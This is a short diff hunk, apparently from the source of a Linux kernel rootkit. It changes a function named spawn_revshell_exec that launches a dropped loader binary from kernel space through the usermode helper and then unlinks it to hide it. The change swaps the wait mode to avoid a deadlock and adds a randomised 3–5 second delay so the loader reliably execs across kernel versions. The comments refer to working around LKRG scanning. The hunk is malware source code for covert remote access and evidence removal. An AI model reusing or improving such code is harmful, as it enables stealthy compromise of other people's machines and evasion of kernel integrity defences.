@@ -230,11 +230,12 @@ notrace static void spawn_revshell_exec(void)
         call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
         nch_unlink_file(tmp_path);
 #else
-        /* >=4.17 ftrace: UMH_WAIT_EXEC guarantees loader exec starts before
-         * unlink. With UMH_NO_WAIT the 500ms jitter was insufficient on slow
-         * TCG schedulers after removing the accidental lkrg_scan delay
-         * (Debian 12 6.1 regression: loader binary unlinked before exec). */
-        call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
+        /* >=4.17 ftrace: UMH_NO_WAIT avoids kmod_wq/system_wq deadlock.
+         * Sleep 3-5s before unlink — enough for exec to map the binary
+         * on any TCG scheduler (500ms was too short after removing the
+         * accidental lkrg_scan delay; 6.1 Debian needs ~2s for exec setup). */
+        call_usermodehelper_exec(sub_info, UMH_NO_WAIT);
+        msleep(3000 + (get_random_u32() % 2000)); /* 3-5s */
         nch_unlink_file(tmp_path);
 #endif
     }
